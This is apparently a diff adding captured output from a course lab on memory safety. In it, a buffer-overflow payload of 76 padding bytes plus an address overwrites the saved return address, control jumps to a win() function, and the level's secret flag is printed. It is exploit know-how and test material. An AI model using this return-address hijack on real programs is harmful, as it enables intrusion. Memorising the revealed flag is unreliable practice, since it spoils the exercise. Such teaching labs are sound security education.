@@ -1,0 +1,9 @@
+Say something: You said: AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAæ‘Ôÿÿ4Žú÷
+[+] win() executed -- control flow hijacked!
+[+] Secret flag: flag{cs161-memory-safety-pwned}
+
+[*] saved-EIP offset = 76 bytes
+[*] win() @ 0x080491e6
+
+[PASS] Level 2: return address hijacked to win()
+exit_status=0
